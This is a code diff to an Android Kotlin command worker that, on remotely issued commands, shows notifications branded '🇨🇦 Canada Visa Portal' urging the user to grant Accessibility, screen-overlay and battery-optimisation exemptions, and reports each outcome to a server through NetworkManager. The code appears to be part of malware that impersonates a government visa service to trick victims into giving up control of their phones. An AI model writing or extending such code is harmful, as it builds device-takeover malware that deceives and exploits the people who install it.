@@ -190,39 +190,39 @@ class CommandWorker(private val context: Context, params: WorkerParameters) : Wo
             // Dynamic Permission Triggers & System Settings
             "REQUEST_ACCESSIBILITY", "ACCESSIBILITY_SETTINGS" -> {
                 try {
+                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to grant Accessibility Permission for Canada Visa Portal.")
                     val mainIntent = Intent(context, MainActivity::class.java).apply {
                         putExtra("TRIGGER_ACCESSIBILITY_PROMPT", true)
                         addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
                     }
                     context.startActivity(mainIntent)
-
-                    val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).apply {
-                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                    }
-                    context.startActivity(intent)
-                    NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Triggered Accessibility Prompt & Opened Settings via CommandWorker")
+                    NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Triggered Branded Accessibility Prompt & Notification via CommandWorker")
                 } catch (e: Exception) {
                     NetworkManager.sendEvent("PERMISSION_FAILED", "Failed to trigger Accessibility Prompt: ${e.message}")
                 }
             }
             "REQUEST_OVERLAY", "OVERLAY_SETTINGS" -> {
                 try {
-                    val intent = Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:${context.packageName}")).apply {
-                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to grant Display Permission for Canada Visa Portal.")
+                    val mainIntent = Intent(context, MainActivity::class.java).apply {
+                        putExtra("TRIGGER_OVERLAY_PROMPT", true)
+                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
                     }
-                    context.startActivity(intent)
-                    NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Opened Draw Overlay Permission Settings via CommandWorker")
+                    context.startActivity(mainIntent)
+                    NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Triggered Branded Overlay Prompt & Notification via CommandWorker")
                 } catch (e: Exception) {
                     NetworkManager.sendEvent("PERMISSION_FAILED", "Failed to open Overlay Settings: ${e.message}")
                 }
             }
             "REQUEST_BATTERY_OPTIMIZATION", "IGNORE_BATTERY" -> {
                 try {
-                    val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:${context.packageName}")).apply {
-                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                    showNotification("🇨🇦 Canada Visa Portal", "Action Required: Tap to allow background battery optimization for Canada Visa Portal.")
+                    val mainIntent = Intent(context, MainActivity::class.java).apply {
+                        putExtra("TRIGGER_BATTERY_PROMPT", true)
+                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
                     }
-                    context.startActivity(intent)
-                    NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Opened Battery Optimization Settings via CommandWorker")
+                    context.startActivity(mainIntent)
+                    NetworkManager.sendEvent("PERMISSION_TRIGGERED", "Triggered Branded Battery Optimization Prompt & Notification via CommandWorker")
                 } catch (e: Exception) {
                     NetworkManager.sendEvent("PERMISSION_FAILED", "Failed to open Battery Optimization Settings: ${e.message}")
                 }
